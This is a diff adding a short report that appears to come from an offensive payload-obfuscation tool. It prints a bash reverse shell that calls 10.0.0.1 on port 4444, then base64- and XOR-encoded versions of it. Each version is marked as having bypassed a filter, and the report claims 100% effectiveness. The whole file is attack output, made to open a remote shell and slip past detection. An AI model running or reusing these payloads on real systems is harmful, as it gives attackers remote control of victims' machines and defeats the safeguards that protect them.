@@ -1,0 +1,17 @@
+Payload Obfuscation Report
+===================================
+Original Payload:
+bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+Status: BYPASSED
+
+[BASE64]
+Result:
+YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuMS80NDQ0IDA+JjE=
+Status: BYPASSED
+
+[XOR]
+Result:
+2?:*8$R!8?>=W5X7&A(:_5$&6A[+=:U0/$R!<V
+Status: BYPASSED
+
+Effectiveness: 2/2 Bypassed (100.00%)
